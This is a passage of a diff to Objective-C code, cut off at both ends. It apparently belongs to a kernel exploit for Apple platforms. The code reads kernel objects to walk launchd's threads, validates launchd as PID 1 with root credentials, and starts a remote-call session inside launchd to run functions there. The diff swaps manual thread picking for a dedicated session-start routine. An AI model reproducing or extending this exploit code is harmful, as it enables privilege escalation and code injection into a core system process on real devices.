-                         i, (unsigned long long)curThr, (unsigned long long)tro,
-                         c.ctid, (unsigned long long)optQ,
-                         (unsigned long long)actPtr, c.clean];
-                        if (nCands < 8) cands[nCands++] = c;
-
-                        uint64_t nextThr = KPRReadKObjPtr(curThr + kKPRThreadTaskChainOff);
-                        if (!nextThr || nextThr == curThr || nextThr == listHead ||
-                            nextThr == firstThr) break;
-                        curThr = nextThr;
-                    }
-
-                    int pick = -1;
-                    for (int i = 1; i < nCands; i++) {
-                        if (cands[i].clean) { pick = i; break; }
-                    }
-                    if (pick < 0) {
-                        for (int i = 0; i < nCands; i++) {
-                            if (cands[i].clean) { pick = i; break; }
-                        }
-                    }
-
                     if (!launchdProc || lPid != 1 || lPrTask != launchdTask || lCredUid != 0) {
                         verdict = @"LAUNCHD_PROC_VALIDATION_FAIL";
                         summary = @"launchd proc/ucred validation failed";
-                    } else if (pick < 0) {
-                        verdict = @"NO_CLEAN_LAUNCHD_THREAD";
-                        summary = @"No clean launchd thread (self RC passed)";
                     } else {
                         // Per-target shared-cache slide correction if present.
                         int64_t fnAdjust = 0;
@@ -1457,16 +1664,15 @@ static uint64_t KPRTargetFn(uint64_t localFn, int64_t adjust) {
                                 }
                             }
                         }
-                        [report appendFormat:@"launchd selected thread[%d]=0x%llx tro=0x%llx fnAdjust=%lld\n",
-                         pick, (unsigned long long)cands[pick].thread,
-                         (unsigned long long)cands[pick].tro, (long long)fnAdjust];
+                        [report appendFormat:@"launchd fnAdjust=%lld\n", (long long)fnAdjust];
 
                         KPRSession ls;
-                        if (!KPRSessionStart(&ls, cands[pick].thread, cands[pick].tro,
-                                             launchdTask, slide, selfTask,
-                                             report, "launchd")) {
-                            verdict = @"LAUNCHD_SESSION_START_FAIL";
-                            summary = @"launchd session start failed (self OK)";
+                        NSString *ldVerdict = nil;
+                        NSString *ldSummary = nil;
+                        if (!KPRLaunchdSessionStart(&ls, launchdTask, slide, selfTask,
+                                                    report, "launchd", &ldVerdict, &ldSummary)) {
+                            verdict = ldVerdict ?: @"LAUNCHD_SESSION_START_FAIL";
+                            summary = ldSummary ?: @"launchd session start failed (self OK)";
                         } else {
                             uint64_t rPidR = 0, rUidR = 0, rEuidR = 0;
                             BOOL pidCall = KPRSessionCall(&ls,
